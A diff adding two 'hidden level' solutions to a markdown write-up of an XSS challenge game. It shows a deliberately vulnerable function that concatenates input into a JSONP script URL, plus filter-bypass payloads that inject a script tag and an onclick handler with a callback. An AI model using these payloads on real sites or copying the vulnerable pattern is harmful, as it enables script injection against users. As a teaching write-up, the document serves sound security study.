@@ -953,7 +953,49 @@ http://statichtml.com/2011/spidermonkey-function-hoisting.html.
 [history API]: http://www.whatwg.org/specs/web-apps/current-work/multipage/history.html
 
 » [Top](#index)
- 
+
+## [Hidden Level -2]
+
+### Code
+```javascript
+```
+
+### Solution
+```html
+"><script>@if(0)#@end;prompt(1)@if(0)#@end</script>
+```
+### Background Info
+
+» [Top](#index)
+
+## [Hidden Level -3]
+Another hidden level! Here, we are able to influence two different contexts with one single injection. One is an API call sent over to the folks at Twitter, the other one is a string concatenation into a HTML element. We cannot seem to inject new parameters - and we definitely cannot break the HTML and create new elements. Bummer. 
+
+### Code
+```javascript
+function escape(input) {
+    // I iz fabulous cat
+    // cat hatez dem charz
+    var query = input.replace(/[&#>]/g, '');
+    var script = document.createElement('script');
+    // find me on Twttr
+    script.src = 'https://cdn.syndication.twitter.com/widgets/tweetbutton/count.json?url=' + query + '&callback=swag';
+    return '<input name="query" type="hidden" value="' + query + '">' +
+        script.outerHTML;
+}   
+```
+
+### Solution
+```html
+"onclick=prompt(1) id="a";callback=a.click;
+```
+### Background Info
+In this challenge, the successful attack made use of a "misunderstanding" between the filtering script and the actual API. The script tried to oppress usage of characters allowing for a break-out or a change in API parameters. But we could bypass that by using `;` instead of `&`. Then, we simply inject a click-handler that would listen and wait for the API to actually fire the event - and hence execute the desired `prompt`.
+
+Note, that the API changed recently so the PoC doesn't work any much longer. Still, bugs like that are not as uncommon as it seems! 
+
+» [Top](#index)
+
 ## [Hidden Level -4]
 This level poses a seemingly impossible challenge, a challenge, that can often be found in real-life injections as well. And a challenge, that seems related to the hidden level "-1". We can inject into an existing `onload` event attribute, but we cannot escape the attribute and create new attributes. 
 
